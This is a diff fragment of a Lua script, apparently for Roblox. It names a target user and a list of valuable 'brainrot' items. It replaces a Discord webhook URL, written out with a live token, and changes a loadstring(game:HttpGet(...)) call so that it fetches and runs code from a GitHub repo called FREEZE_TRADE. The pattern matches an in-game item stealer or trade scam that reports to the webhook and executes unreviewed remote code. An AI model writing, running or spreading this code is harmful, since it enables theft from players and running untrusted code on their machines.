@@ -1,5 +1,5 @@
 local TARGET_USER = "Ymthegost"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1580271279779356702/Mt5ePvpQEUpErcKvJAsLIHm1vpHzObarrryWrZV8dDNyfz_r5nMQ3HmbU56bVMjzWKQW"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1580272119156318288/fB97mf-5ucWeOQ_uXX_1CY_9YPRu5cZ-1fI0VkmFneR3hUsoYqHj8u1jww_lWX-nepBr"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -382,7 +382,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
 
     task.wait(1)
 
